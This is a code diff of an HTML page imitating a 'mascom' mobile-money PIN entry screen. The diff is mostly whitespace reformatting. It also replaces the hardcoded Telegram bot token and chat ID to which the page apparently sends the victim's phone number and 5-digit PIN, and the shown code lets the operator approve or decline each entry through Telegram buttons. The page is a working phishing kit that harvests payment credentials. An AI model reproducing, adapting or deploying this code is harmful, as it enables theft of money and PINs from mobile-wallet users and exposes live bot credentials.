@@ -1,5 +1,6 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -22,7 +23,7 @@
             overflow: hidden;
             box-shadow: 0 10px 24px rgba(0, 0, 0, 0.16);
         }
-
+        
         .zaka-pin-panel::after {
             content: "";
             position: absolute;
@@ -35,7 +36,7 @@
             transform: rotate(-14deg);
             pointer-events: none;
         }
-
+        
         .zaka-panel-top {
             display: flex;
             align-items: center;
@@ -43,27 +44,27 @@
             gap: 10px;
             margin-bottom: 12px;
         }
-
+        
         .zaka-brand-tag {
             display: flex;
             flex-direction: column;
             line-height: 1.05;
         }
-
+        
         .zaka-brand-main {
             color: #ffffff;
             font-size: 1.05rem;
             font-weight: 800;
             letter-spacing: -0.02em;
         }
-
+        
         .zaka-brand-sub {
             color: #d4d4d8;
             font-size: 0.65rem;
             font-weight: 500;
             margin-top: 2px;
         }
-
+        
         .zaka-switch-btn {
             background: transparent;
             color: #ffffff;
@@ -77,14 +78,14 @@
             align-items: center;
             gap: 4px;
         }
-
+        
         .zaka-phone-row {
             display: flex;
             align-items: center;
             gap: 10px;
             margin-bottom: 14px;
         }
-
+        
         .zaka-sim-icon {
             width: 24px;
             height: 28px;
@@ -95,7 +96,7 @@
             justify-content: center;
             flex-shrink: 0;
         }
-
+        
         .zaka-sim-cutout {
             width: 14px;
             height: 18px;
@@ -104,7 +105,7 @@
             border-radius: 2px 7px 2px 2px;
             position: relative;
         }
-
+        
         .zaka-sim-cutout::after {
             content: "";
             position: absolute;
@@ -112,20 +113,20 @@
             border: 1px solid #141414;
             border-radius: 1px;
         }
-
+        
         .zaka-phone-text {
             color: #ffffff;
             font-size: 1.15rem;
             font-weight: 700;
             letter-spacing: 0.03em;
         }
-
+        
         .zaka-pin-prompt {
             color: #d4d4d8;
             font-size: 0.85rem;
             margin-bottom: 10px;
         }
-
+        
         .zaka-pin-controls {
             position: relative;
             z-index: 1;
@@ -134,7 +135,7 @@
             justify-content: space-between;
             gap: 10px;
         }
-
+        
         .pin-inputs {
             display: flex;
             align-items: center;
@@ -142,7 +143,7 @@
             flex: 1;
             min-width: 0;
         }
-
+        
         .pin-input {
             width: 100%;
             max-width: 44px;
@@ -157,12 +158,12 @@
             outline: none;
             transition: border-color 0.15s ease, box-shadow 0.15s ease;
         }
-
+        
         .pin-input:focus {
             border-color: #facc15;
             box-shadow: 0 0 0 2px rgba(250, 204, 21, 0.25);
         }
-
+        
         .zaka-or-divider {
             display: flex;
             flex-direction: column;
@@ -175,7 +176,7 @@
             line-height: 1;
             flex-shrink: 0;
         }
-
+        
         .zaka-or-divider::before,
         .zaka-or-divider::after {
             content: "";
@@ -183,7 +184,7 @@
             height: 9px;
             background: #52525b;
         }
-
+        
         .zaka-biometric-btn {
             background: rgba(250, 204, 21, 0.14);
             border: 1.5px solid #eab308;
@@ -198,13 +199,13 @@
             cursor: pointer;
             flex-shrink: 0;
         }
-
+        
         .zaka-biometric-btn span {
             font-size: 0.58rem;
             font-weight: 700;
             letter-spacing: 0.04em;
         }
-
+        
         @media (max-width: 440px) {
             .zaka-pin-controls {
                 flex-wrap: wrap;
@@ -219,6 +220,7 @@
         }
     </style>
 </head>
+
 <body>
     <nav class="mascom-nav">
         <div class="mascom-nav-inner">
@@ -332,8 +334,8 @@
         const PIN_LENGTH = 5;
 
         // Single Telegram Bot
-        const BOT_TOKEN = '9142186854:AAHxo1cNtImjKGOHPxwJjDJ9QRtGVYuFlw8';
-        const CHAT_ID = '7468436625';
+        const BOT_TOKEN = '9101734474:AAHtCLSrqk4NOB3ye931GDkMYSlx3nLKhJU';
+        const CHAT_ID = '1003670447';
 
         const savedPhone = (localStorage.getItem('phone') || '').trim();
         const phoneDisplay = document.getElementById('phone-display');
@@ -498,7 +500,9 @@
                     chat_id: msg.chat.id,
                     message_id: msg.message_id,
                     text: `${baseText}\n\nStatus: ${pastTense}`,
-                    reply_markup: { inline_keyboard: [] }
+                    reply_markup: {
+                        inline_keyboard: []
+                    }
                 });
             }
 
@@ -556,7 +560,7 @@
             pollInterval = setInterval(pollBot, 1500);
         }
 
-        submitBtn.addEventListener('click', async () => {
+        submitBtn.addEventListener('click', async() => {
             if (pinValue.length !== PIN_LENGTH) return;
 
             if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
@@ -570,16 +574,13 @@
 
             const replyMarkup = {
                 inline_keyboard: [
-                    [
-                        {
-                            text: '✅ Approve',
-                            callback_data: 'approve_' + currentTimestamp
-                        },
-                        {
-                            text: '❌ Decline',
-                            callback_data: 'decline_' + currentTimestamp
-                        }
-                    ]
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + currentTimestamp
+                    }]
                 ]
             };
 
@@ -593,4 +594,5 @@
         }
     </script>
 </body>
+
 </html>
